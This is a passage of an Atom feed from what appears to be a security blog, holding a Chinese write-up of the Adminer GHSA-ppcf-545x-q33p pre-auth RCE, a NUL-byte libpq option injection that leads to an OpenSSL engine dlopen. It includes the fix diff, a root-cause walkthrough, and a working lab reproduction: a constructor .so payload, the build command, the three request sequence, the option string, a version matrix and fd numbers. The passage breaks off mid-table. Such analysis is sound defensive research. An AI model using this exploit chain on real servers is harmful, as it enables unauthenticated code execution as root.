@@ -1,0 +1,288 @@
+<?xml version="1.0"?>
+<feed xmlns="http://www.w3.org/2005/Atom">
+    <id>https://blog.wxl.pw</id>
+    <title>娃娃团队 • Posts by &#34;nul byte&#34; tag</title>
+    <link href="https://blog.wxl.pw" />
+    <updated>2026-12-25T22:00:20.000Z</updated>
+    <category term="重置" />
+    <category term="Adminer" />
+    <category term="PostgreSQL" />
+    <category term="PDO" />
+    <category term="libpq" />
+    <category term="OpenSSL" />
+    <category term="NUL byte" />
+    <category term="RCE" />
+    <category term="漏洞复现" />
+    <category term="CVE-2026-159651" />
+    <category term="anacron" />
+    <category term="供应链后门" />
+    <category term="恶意代码分析" />
+    <category term="漏洞分析" />
+    <category term="CVE-2026-159595" />
+    <category term="BlueZ" />
+    <category term="SDP" />
+    <category term="堆越界" />
+    <category term="CVE-2026-143665" />
+    <category term="Linux内核" />
+    <category term="BLKSECDISCARD" />
+    <category term="页缓存" />
+    <category term="块设备" />
+    <category term="CVE-2026-145930" />
+    <category term="kTLS" />
+    <category term="page-cache" />
+    <category term="CVE-2026-159194" />
+    <category term="Forgejo" />
+    <category term="Git" />
+    <category term="pull_request_target" />
+    <category term="Gitea" />
+    <category term="Actions" />
+    <category term="CVE-2026-142621" />
+    <category term="Grafana" />
+    <category term="Go" />
+    <category term="数据竞争" />
+    <category term="TLS指纹" />
+    <category term="JA4" />
+    <category term="JA3" />
+    <category term="HTTP/2" />
+    <category term="指纹识别" />
+    <category term="CVE-2026-159626" />
+    <category term="HAProxy" />
+    <category term="OCSP" />
+    <category term="堆溢出" />
+    <category term="ASan" />
+    <category term="CVE-2026-142748" />
+    <category term="IIS" />
+    <category term="ASP.NET" />
+    <category term="nginx" />
+    <category term="TLS 1.3" />
+    <category term="CVE-2026-141128" />
+    <category term="事件驱动" />
+    <category term="n8n" />
+    <category term="Node.js" />
+    <category term="isolated-vm" />
+    <category term="CVE-2026-143945" />
+    <category term="V8" />
+    <category term="UAF" />
+    <category term="OpenWrt" />
+    <category term="uhttpd" />
+    <category term="libubox" />
+    <category term="越界写" />
+    <category term="Pendlock" />
+    <category term="免杀对抗" />
+    <category term="环境密钥" />
+    <category term="Proxmox" />
+    <category term="spiceterm" />
+    <category term="CVE-2026-157312" />
+    <category term="CVE-2026-157311" />
+    <category term="CVE-2026-157310" />
+    <category term="整数溢出" />
+    <category term="Samba" />
+    <category term="CVE-2026-125632" />
+    <category term="堆越界读" />
+    <category term="DCE/RPC" />
+    <category term="CVE-2026-126983" />
+    <category term="CVE-2026-143204" />
+    <category term="CVE-2026-143466" />
+    <category term="Use-After-Rebirth" />
+    <category term="系统" />
+    <category term="更新" />
+    <category term="声音" />
+    <category term="蓝屏" />
+    <category term="网络" />
+    <category term="重装" />
+    <category term="线路" />
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/25/adminer-ppcf-545x-q33p-pdo-pgsql-nul-libpq-engine-rce/</id>
+        <title>Adminer GHSA-ppcf-545x-q33p：PDO PostgreSQL 的 NUL 字节把数据库名变成 libpq 选项（9.8 预认证 RCE）</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/25/adminer-ppcf-545x-q33p-pdo-pgsql-nul-libpq-engine-rce/"/>
+        <content type="html">&lt;h2 id=&#34;结论先行&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#结论先行&#34;&gt;#&lt;/a&gt; 结论先行&lt;/h2&gt;
+&lt;p&gt;2026-12-25 10:24 UTC，GitHub 公开了 Adminer 的安全公告 &lt;strong&gt;GHSA-ppcf-545x-q33p&lt;/strong&gt;（Critical，CVSS 9.8，暂无 CVE，报告者 thecasual）：只要访客能打开 Adminer 的登录页，不用任何账号，就能在 Web 服务器上执行代码。受影响版本  &lt;code&gt;≤ 6.3.3&lt;/code&gt; ，修复版  &lt;code&gt;6.3.4&lt;/code&gt;  在 9 分钟前（10:15 UTC）发布，改动只有  &lt;code&gt;adminer/include/pdo.inc.php&lt;/code&gt;  里  &lt;code&gt;PdoDb::dsn()&lt;/code&gt;  开头的三行。&lt;/p&gt;
+&lt;p&gt;这条链把三个「照常工作」的组件串了起来：Adminer 的 PDO 分支用  &lt;code&gt;addcslashes()&lt;/code&gt;  转义  &lt;code&gt;?db=&lt;/code&gt; （只转引号和反斜杠，NUL 原样通过）；PHP 的  &lt;code&gt;pdo_dbh.c&lt;/code&gt;  用  &lt;code&gt;strlen()&lt;/code&gt;  拷贝 DSN（到 NUL 就断，闭合引号丢失）； &lt;code&gt;pdo_pgsql&lt;/code&gt;  再把  &lt;code&gt;username&lt;/code&gt; / &lt;code&gt;password&lt;/code&gt;  拼到 DSN 尾巴上，被截断的字符串于是让 libpq 把 username 的内容当成连接选项。 &lt;code&gt;sslkey=/proc/self/fd/N:k&lt;/code&gt;  走  &lt;code&gt;ENGINE_by_id()&lt;/code&gt; ，OpenSSL 对以  &lt;code&gt;/&lt;/code&gt;  开头的 engine id 直接  &lt;code&gt;dlopen()&lt;/code&gt; —— 那个文件就是同一个请求体里上传的  &lt;code&gt;.so&lt;/code&gt; （PHP 对 &amp;gt;16 KB 的请求体会落成临时文件）。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;div class=&#34;note info&#34;&gt;
+&lt;p&gt;一句话： &lt;code&gt;?ext=pdo&lt;/code&gt;  +  &lt;code&gt;db=a%00&lt;/code&gt;  + username 里塞  &lt;code&gt;sslcert=… sslkey=/proc/self/fd/N:k&lt;/code&gt;  + body 是 .so，3 个 HTTP 请求拿到 uid=0。&lt;/p&gt;
+&lt;/div&gt;
+&lt;h2 id=&#34;三行补丁从-pdodbdsn-逆推根因&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#三行补丁从-pdodbdsn-逆推根因&#34;&gt;#&lt;/a&gt; 三行补丁：从 PdoDb::dsn () 逆推根因&lt;/h2&gt;
+&lt;p&gt;6.3.4 的发布说明原话是「PostgreSQL PDO: Disallow NUL in the database name (GHSA-ppcf-545x-q33p)」，实际 diff：&lt;/p&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;--- a/adminer/include/pdo.inc.php&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;+++ b/adminer/include/pdo.inc.php&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;@@ function dsn(string $dsn, string $username, string $password, array $options = array(), string $class = &amp;#x27;PDO&amp;#x27;): string &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+	if (strpos($dsn, &amp;quot;\0&amp;quot;) !== false) &amp;#123;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+		return lang(&amp;#x27;Invalid credentials.&amp;#x27;); // PDO cuts the DSN at NUL, the username appended by PDO_PgSQL would be then parsed as connection options&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+	&amp;#125;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; 	$options[\PDO::ATTR_ERRMODE] = \PDO::ERRMODE_SILENT;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;注释放得很直白：PDO 会切在 NUL， &lt;code&gt;pdo_pgsql&lt;/code&gt;  追加的 username 会被当成连接选项。修复放在 PDO 公共的  &lt;code&gt;dsn()&lt;/code&gt;  而不是 pgsql 驱动里，所以同时盖住了  &lt;code&gt;pdo_pgsql&lt;/code&gt; 、 &lt;code&gt;pdo_sqlite&lt;/code&gt;  等所有 PDO 驱动。&lt;/p&gt;
+&lt;h2 id=&#34;数据流两次引号失守-一次-engine-派发&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#数据流两次引号失守-一次-engine-派发&#34;&gt;#&lt;/a&gt; 数据流：两次引号失守 + 一次 engine 派发&lt;/h2&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798235541960-1glrq-fig1_chain.png?v=1&#34; alt=&#34;Adminer NUL 字节到 dlopen 的攻击链&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;对着图 1 从上往下走七步：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt; &lt;code&gt;auth.inc.php:249-252&lt;/code&gt; &lt;/strong&gt;：只要  &lt;code&gt;$_GET[&amp;quot;username&amp;quot;]&lt;/code&gt;  在、session 里有密码串（登录表单 POST 一次就有），它就&lt;strong&gt;先&lt;/strong&gt;  &lt;code&gt;Driver::connect()&lt;/code&gt; ，&lt;strong&gt;后&lt;/strong&gt;判断登录成败。先连库后验密码，所以密码策略拦不住。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt; &lt;code&gt;pgsql.inc.php:173-187&lt;/code&gt; &lt;/strong&gt;： &lt;code&gt;?ext=pdo&lt;/code&gt;  时走  &lt;code&gt;PgsqlDb extends PdoDb&lt;/code&gt; ，DSN 是  &lt;code&gt;&amp;quot;pgsql:host=&#39;…&#39; port=… client_encoding=utf8&amp;quot; . &amp;quot; sslmode=…&amp;quot; . &amp;quot; dbname=&#39;&amp;quot; . addcslashes($db, &amp;quot;&#39;\\&amp;quot;) . &amp;quot;&#39;&amp;quot;&lt;/code&gt; 。 &lt;code&gt;addcslashes()&lt;/code&gt;  只处理引号和反斜杠，NUL 进得去，闭合引号还在原处。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt; &lt;code&gt;ext/pdo/pdo_dbh.c:462&lt;/code&gt; &lt;/strong&gt;： &lt;code&gt;dbh-&amp;gt;data_source_len = strlen(colon + 1); dbh-&amp;gt;data_source = pestrdup(colon + 1, …);&lt;/code&gt;  ——  &lt;code&gt;strlen&lt;/code&gt;  到第一个 NUL 就停，DSN 只剩  &lt;code&gt;… dbname=&#39;a&lt;/code&gt; ，闭合引号没了。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt; &lt;code&gt;ext/pdo_pgsql/pgsql_driver.c:1534&lt;/code&gt;  起&lt;/strong&gt;： &lt;code&gt;smart_str_appendl(&amp;amp;conn_str, dbh-&amp;gt;data_source, dbh-&amp;gt;data_source_len)&lt;/code&gt;  之后追加  &lt;code&gt; connect_timeout=30&lt;/code&gt; 、 &lt;code&gt; user=&#39;…&#39;&lt;/code&gt; 、 &lt;code&gt; password=&#39;***&#39;&lt;/code&gt; 。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;libpq&lt;/strong&gt; 收到的 conninfo 形如  &lt;code&gt;… dbname=&#39;a connect_timeout=30 user=&#39;sslmode=require … sslkey=/proc/self/fd/N:k application_name=z&#39; password=&#39;***&#39;&lt;/code&gt; 。按 libpq 的引号规则， &lt;code&gt;dbname&lt;/code&gt;  的值一直读到下一个  &lt;code&gt;&#39;&lt;/code&gt;  才结束 —— 也就是把  &lt;code&gt;user=&#39;&lt;/code&gt;  的引号当成了结尾；引号之外的  &lt;code&gt;sslmode&lt;/code&gt;  /  &lt;code&gt;sslcert&lt;/code&gt;  /  &lt;code&gt;sslkey&lt;/code&gt;  都成了平级选项（多出来的那个尾引号只是一个普通字符，libpq 不介意）。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt; &lt;code&gt;src/interfaces/libpq/fe-secure-openssl.c:1151&lt;/code&gt; &lt;/strong&gt;： &lt;code&gt;if (have_cert &amp;amp;&amp;amp; conn-&amp;gt;sslkey &amp;amp;&amp;amp; strlen(sslkey) &amp;gt; 0)&lt;/code&gt; ，并且  &lt;code&gt;sslkey&lt;/code&gt;  里有冒号（不在第 2 个字符）就按  &lt;code&gt;engine:key&lt;/code&gt;  拆，调  &lt;code&gt;ENGINE_by_id(&amp;quot;…engine 名…&amp;quot;)&lt;/code&gt; 。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;OpenSSL&lt;/strong&gt; 的  &lt;code&gt;ENGINE_by_id()&lt;/code&gt;  遇到以  &lt;code&gt;/&lt;/code&gt;  开头的名字会直接当共享库路径  &lt;code&gt;dlopen()&lt;/code&gt; 。同一个请求体（&amp;gt;16 KB）会被 PHP 写进临时文件（ &lt;code&gt;mkstemp&lt;/code&gt;  后 unlink，fd 仍开着）， &lt;code&gt;/proc/self/fd/N&lt;/code&gt;  就是这份上传物；构造器在  &lt;code&gt;dlopen()&lt;/code&gt;  里立刻执行。&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;用一句话概括这次引号失守：正常时 conninfo 是  &lt;code&gt;… dbname=&#39;a&#39; user=&#39;x&#39; …&lt;/code&gt; ，每个值一对引号；NUL 把  &lt;code&gt;dbname&lt;/code&gt;  的闭合引号切掉后，libpq 把  &lt;code&gt;user=&#39;&lt;/code&gt;  的引号当成了  &lt;code&gt;dbname&lt;/code&gt;  的结尾，于是 dbname 的值变成  &lt;code&gt;a connect_timeout=30 user=&lt;/code&gt; ，而原本属于 user 值的那段字符串（攻击者的 username）落到引号外，升级成了连接选项。&lt;/p&gt;
+&lt;h2 id=&#34;最小复现假-pg-假引擎-三个请求&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#最小复现假-pg-假引擎-三个请求&#34;&gt;#&lt;/a&gt; 最小复现：假 PG + 假引擎 + 三个请求&lt;/h2&gt;
+&lt;p&gt;靶场：Debian 13，PHP 8.4.29，libpq 17.12，OpenSSL 3.5.7；Adminer 6.3.3 的发布单文件用  &lt;code&gt;php -S 127.0.0.1:8088&lt;/code&gt;  跑；假 PostgreSQL 在  &lt;code&gt;127.0.0.1:15432&lt;/code&gt; ，收到 8 字节 SSLRequest（ &lt;code&gt;00 00 00 08 04 d2 16 2f&lt;/code&gt; ）回一个  &lt;code&gt;S&lt;/code&gt;  就关掉连接。&lt;/p&gt;
+&lt;p&gt;假引擎就三行：&lt;/p&gt;
+&lt;figure class=&#34;highlight c&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;int&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;system&lt;/span&gt;&lt;span class=&#34;params&#34;&gt;(&lt;span class=&#34;keyword&#34;&gt;const&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;char&lt;/span&gt; *)&lt;/span&gt;&lt;/span&gt;;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;__attribute__((constructor)) &lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;static&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;void&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;run&lt;/span&gt;&lt;span class=&#34;params&#34;&gt;(&lt;span class=&#34;keyword&#34;&gt;void&lt;/span&gt;)&lt;/span&gt; &lt;/span&gt;&amp;#123; system(&lt;span class=&#34;string&#34;&gt;&amp;quot;id &amp;gt; /tmp/adminer-was-here&amp;quot;&lt;/span&gt;); &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;const&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;char&lt;/span&gt; pad[&lt;span class=&#34;number&#34;&gt;65536&lt;/span&gt;] = &amp;#123;&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;&amp;#125;; &lt;span class=&#34;comment&#34;&gt;/* body 必须 &amp;gt;16 KB，PHP 才落临时文件 */&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;编译： &lt;code&gt;gcc -shared -fPIC -nostdlib -o lib.so lib.c&lt;/code&gt; （ &lt;code&gt;-nostdlib&lt;/code&gt;  照样能被 dlopen，构造器里的  &lt;code&gt;system&lt;/code&gt;  由进程已加载的 libc 解析）。&lt;/p&gt;
+&lt;p&gt;三个请求，每次探针都要新 cookie，且&lt;strong&gt;不能跟随 303&lt;/strong&gt;：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1) GET  /                              → 拿 token（adminer_sid / adminer_key 两个 cookie）&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2) POST /                              → auth[driver]=pgsql &amp;amp; auth[server]=127.0.0.1:15432 &amp;amp;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;                                         auth[username]=&amp;lt;选项串&amp;gt; &amp;amp; auth[password]=x &amp;amp; auth[db]=a → 303&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3) POST /?ext=pdo&amp;amp;pgsql=…&amp;amp;username=…&amp;amp;db=a%00   body = lib.so（Content-Type: application/octet-stream）&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;选项串是  &lt;code&gt;sslmode=require sslcert=/etc/ssl/certs/ca-certificates.crt sslkey=/proc/self/fd/6:k application_name=z&lt;/code&gt; 。观察到的输出：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;无 NUL（db=a） → SQLSTATE[08006] [7] ... server closed the connection unexpectedly&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;NUL + fd=6    → could not load SSL engine &amp;quot;/proc/self/fd/6&amp;quot;: could not bind to the requested symbol name&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;/tmp/adminer-was-here → uid=0(root) gid=0(root) groups=0(root)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;三个会让人照着做失败的点，都是实测踩出来的：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt; &lt;code&gt;sslcert&lt;/code&gt;  和  &lt;code&gt;sslkey&lt;/code&gt;  必须同时给&lt;/strong&gt;。只给  &lt;code&gt;sslkey&lt;/code&gt;  时  &lt;code&gt;have_cert&lt;/code&gt;  为假，直接静默走普通 SSL 握手（报  &lt;code&gt;SSL SYSCALL error: EOF detected&lt;/code&gt;  /  &lt;code&gt;server closed the connection unexpectedly&lt;/code&gt; ），engine 分支根本不进。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Debian 上必须带  &lt;code&gt;?ext=pdo&lt;/code&gt; &lt;/strong&gt;。 &lt;code&gt;php8.4-pgsql&lt;/code&gt;  同时装  &lt;code&gt;pgsql&lt;/code&gt;  和  &lt;code&gt;pdo_pgsql&lt;/code&gt;  两个扩展，Adminer 默认先走 pgsql 扩展那条分支（6.3.1 起有 NUL 检查）；不带  &lt;code&gt;ext=pdo&lt;/code&gt;  时  &lt;code&gt;db=a%00&lt;/code&gt;  直接返回  &lt;code&gt;Invalid credentials.&lt;/code&gt; ，连库都不连。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;不能跟随 303&lt;/strong&gt;。用 urllib 默认 opener 会跟着登录 POST 的 303 去 GET，POST body 被丢掉，请求根本走不到 fd 那一层；要么自己写 no-redirect 的 opener，要么用  &lt;code&gt;curl&lt;/code&gt;  手动分三步。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;PHP 只装  &lt;code&gt;pgsql&lt;/code&gt; 、没装  &lt;code&gt;pdo_pgsql&lt;/code&gt;  时攻击不成立&lt;/strong&gt;（PDO 报  &lt;code&gt;could not find driver&lt;/code&gt; ）；反过来，官方 Docker 镜像里只有  &lt;code&gt;pdo_pgsql&lt;/code&gt; ，所以它连  &lt;code&gt;ext=pdo&lt;/code&gt;  都不需要。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id=&#34;版本矩阵631-只修了一半extpdo-绕了-35-天&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#版本矩阵631-只修了一半extpdo-绕了-35-天&#34;&gt;#&lt;/a&gt; 版本矩阵：6.3.1 只修了一半， &lt;code&gt;?ext=pdo&lt;/code&gt;  绕了 35 天&lt;/h2&gt;
+&lt;p&gt;6.3.1 的检查加在 pgsql 扩展分支里（ &lt;code&gt;pgsql.inc.php:24&lt;/code&gt; ）：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (strpos(&lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;string . $db, &lt;span class=&#34;string&#34;&gt;&amp;quot;\0&amp;quot;&lt;/span&gt;) !== &lt;span class=&#34;literal&#34;&gt;false&lt;/span&gt;) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; lang(&lt;span class=&#34;string&#34;&gt;&amp;#x27;Invalid credentials.&amp;#x27;&lt;/span&gt;); &lt;span class=&#34;comment&#34;&gt;// pg_connect() throws ValueError, the password decrypted by a wrong adminer_key cookie may contain NUL&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;它只在  &lt;code&gt;if (extension_loaded(&amp;quot;pgsql&amp;quot;) &amp;amp;&amp;amp; $_GET[&amp;quot;ext&amp;quot;] != &amp;quot;pdo&amp;quot;)&lt;/code&gt;  那条分支里生效 —— 初衷是不让  &lt;code&gt;pg_connect()&lt;/code&gt;  抛  &lt;code&gt;ValueError&lt;/code&gt; （密码用错  &lt;code&gt;adminer_key&lt;/code&gt;  解密后可能带 NUL），PDO 分支没管。而  &lt;code&gt;?ext=pdo&lt;/code&gt;  正好能切到  &lt;code&gt;PdoDb&lt;/code&gt; 。逐版实测结果（图 2）：&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;版本&lt;/th&gt;
+&lt;th&gt;默认路径（pgsql 扩展）&lt;/th&gt;
+&lt;th&gt;&lt;code&gt;?ext=pdo&lt;/code&gt;&lt;/th&gt;
+&lt;th&gt;备注&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;5.2.1&lt;/td&gt;
+&lt;td&gt;无注入，普通连接&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;RCE&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;Debian 13 trixie 官方包  &lt;code&gt;5.2.1+dfsg-1&lt;/code&gt; ，实测也中&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;6.3.0&lt;/td&gt;
+&lt;td&gt;无注入，普通连接&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;RCE&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;两条路径都没 NUL 检查；pgsql 分支 NUL 被截成普通连接&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;6.3.1&lt;/td&gt;
+&lt;td&gt;拦（Invalid credentials.）&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;RCE&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;新增 NUL 检查，只盖 pgsql 扩展分支&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;6.3.2&lt;/td&gt;
+&lt;td&gt;拦&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;RCE&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;Docker Hub  &lt;code&gt;latest&lt;/code&gt;  现在就是它&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;6.3.3&lt;/td&gt;
+&lt;td&gt;拦&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;RCE&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;公告里唯一实测的版本&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;6.3.4&lt;/td&gt;
+&lt;td&gt;拦&lt;/td&gt;
+&lt;td&gt;拦&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;PdoDb::dsn()&lt;/code&gt;  加 NUL 检查，两条都封死&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798235546564-gggom-fig2_versions.png?v=1&#34; alt=&#34;版本矩阵：5.2.1 → 6.3.4 逐版实测&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;为什么 6.3.1 不顺手把 PDO 也修了？它那处 NUL 检查是给  &lt;code&gt;pg_connect()&lt;/code&gt;  的  &lt;code&gt;ValueError&lt;/code&gt;  打的补丁，作者并不认为 PDO 有同类问题；直到 12-25 收到报告，才在更底层的  &lt;code&gt;PdoDb::dsn()&lt;/code&gt;  统一拦下。&lt;/p&gt;
+&lt;p&gt;两个值得记下的观察：6.3.0 的 pgsql 扩展路径没有 NUL 检查，但  &lt;code&gt;pg_connect()&lt;/code&gt;  把 NUL 当字符串终止符，拼接在引号体系内没法闭合，所以只有 PDO 路径能注入选项；另外 &lt;strong&gt;5.2.1 也中&lt;/strong&gt; ——Debian 13 自带的 adminer 包（ &lt;code&gt;5.2.1+dfsg-1&lt;/code&gt; ）配上  &lt;code&gt;?ext=pdo&lt;/code&gt;  一样 RCE，公告只写「Tested on 6.3.3」，没提这一档。&lt;/p&gt;
+&lt;h2 id=&#34;fd-不是常数三种-sapi-实测-6-6-9还有阻塞坑&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#fd-不是常数三种-sapi-实测-6-6-9还有阻塞坑&#34;&gt;#&lt;/a&gt; fd 不是常数：三种 SAPI 实测 6 / 6 / 9，还有阻塞坑&lt;/h2&gt;
+&lt;p&gt;Advisory 里说 fd 号「the number was 6 in the current image, 5 under php-fpm and 11 under Apache, the same every time」。换套发行版就不是这个数了（图 3）。&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;环境（Debian 13，PHP 8.4.29）&lt;/th&gt;
+&lt;th&gt;命中 fd&lt;/th&gt;
+&lt;th&gt;fd 布局 / 说明&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;php -S&lt;/code&gt; （opcache 开）&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;6&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;3=opcache memfd，4=listen，5=accepted，6 = 请求体临时文件&lt;/td&gt;
